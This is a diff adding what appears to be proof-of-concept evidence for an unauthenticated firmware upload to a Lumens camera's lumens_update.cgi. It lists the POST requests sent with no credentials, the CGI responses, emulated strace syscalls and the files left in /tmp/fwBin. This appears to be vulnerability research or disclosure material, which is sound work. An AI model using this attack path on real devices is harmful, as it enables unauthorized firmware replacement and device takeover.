@@ -1,0 +1,22 @@
+### POST /fw_upgrade/lumens_update.cgi, file part filename="CV620-IP_CV620-NDI_Master_VHB124_poc.bin" (26169655 byte body; no Authorization header, no cookie)
+### CGI response (stdout):
+{"cgiContentLengthString":"26169655", "cgiTmpFileName":"/tmp/fwBin/boa-temp.poc123", "FileName":"CV620-IP_CV620-NDI_Master_VHB124_poc.bin", "result":"success"}
+### decisive syscalls (qemu-arm -strace):
+read(0,0x16008,256) = 256
+rename("/tmp/fwBin/boa-temp.poc123","/tmp/fwBin/CV620-IP_CV620-NDI_Master_VHB124_poc.bin") = 0
+exit_group(0)
+### /tmp/fwBin afterwards:
+    -rw-r--r-- 26169655 CV620-IP_CV620-NDI_Master_VHB124_poc.bin
+
+### POST /fw_upgrade/lumens_update.cgi, file part filename="poc.bin" (26169622 byte body; no Authorization header, no cookie)
+### CGI response (stdout):
+{"cgiContentLengthString":"26169622", "cgiTmpFileName":"/tmp/fwBin/boa-temp.poc123", "FileName":"incorrect", "result":"success"}
+### decisive syscalls (qemu-arm -strace):
+read(0,0x16008,256) = 256
+    read(0,0x16008,256) = 256   [x 102224]
+read(0,0x16008,256) = 22
+read(0,0x16008,256) = 0
+exit_group(0)
+### /tmp/fwBin afterwards:
+    -rw-r--r-- 26169622 boa-temp.poc123
+
